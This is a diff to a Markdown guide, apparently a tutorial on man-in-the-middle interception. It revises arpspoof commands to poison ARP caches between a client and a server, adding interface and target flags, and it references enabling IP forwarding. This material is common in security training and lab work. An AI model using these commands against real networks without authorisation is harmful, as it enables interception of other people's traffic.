@@ -25,9 +25,12 @@ echo 1 > /proc/sys/net/ipv4/ip_forward
 - an *IP address*, if the server is on the client's LAN.
 
 ```sh
-arpspoof client.ip server.ip
-arpspoof server.ip client.ip
+arpspoof -i eth0 -t client.ip server.ip
+arpspoof -i eth0 -t server.ip client.ip
 ```
+
+- `-t` specifies the target. See `man arpspoof`.
+- `-i` specifies the interface. The command `ip addr show` lists the available network interfaces.
 
 Optionally, append ` & > /dev/null` to run the jobs in the background and suppress output. 
 
